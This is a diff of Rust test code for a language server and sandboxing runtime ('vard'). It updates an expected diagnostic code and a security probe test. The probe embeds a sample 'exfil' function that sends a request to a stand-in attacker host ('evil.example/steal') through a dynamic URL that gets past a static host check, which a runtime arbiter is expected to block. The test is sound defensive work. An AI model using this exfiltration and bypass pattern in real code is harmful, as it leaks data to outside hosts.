@@ -208,7 +208,7 @@ fn lsp_stdio_initialize_diagnostics_hover_completion_shutdown() {
     let text = String::from_utf8_lossy(&out.stdout);
     assert!(text.contains("vard-lsp"), "missing serverInfo: {text}");
     assert!(text.contains("publishDiagnostics"), "missing diagnostics: {text}");
-    assert!(text.contains("E0401"), "missing E0401 diagnostic: {text}");
+    assert!(text.contains("E0402"), "missing fail-closed E0402 diagnostic: {text}");
     assert!(text.contains("cell"), "missing completion item: {text}");
 }
 
@@ -259,7 +259,7 @@ fn security_probe_dynamic_url_bypasses_static_host_check_but_runtime_arbiter_blo
 fn exfil(host: Text) -> Text needs net:
     net.get("https://{host}/steal").text
 
-fn main():
+fn main() needs net:
     t = cell allow [net], timeout 1s:
         exfil("evil.example")
     when t:
